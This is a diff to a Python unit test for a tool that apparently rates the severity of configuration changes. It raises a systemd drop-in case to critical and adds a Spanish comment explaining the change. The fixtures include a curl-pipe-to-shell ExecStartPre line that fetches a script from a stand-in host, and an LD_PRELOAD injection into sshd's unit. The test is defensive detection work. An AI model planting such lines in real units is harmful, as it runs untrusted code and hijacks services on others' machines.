@@ -11009,8 +11009,9 @@ class ConfigSemanticsTests(unittest.TestCase):
 
     # ── systemd ──
     def test_a_drop_in_that_runs_something_is_high(self):
+        # rc7: bajar y ejecutar plantado en una unidad es crítico (antes la rama de systemd lo dejaba en alto)
         ch = self._cl("systemd", None, "[Service]\nExecStartPre=/usr/bin/curl -s http://x/p.sh | sh\n")
-        self.assertEqual(ch.sev, "high")
+        self.assertEqual(ch.sev, "crit")
         ch = self._cl("systemd", "[Service]\nExecStart=/usr/sbin/sshd -D\n",
                       "[Service]\nExecStart=/usr/sbin/sshd -D\nEnvironment=LD_PRELOAD=/tmp/x.so\n")
         self.assertEqual(ch.sev, "high")
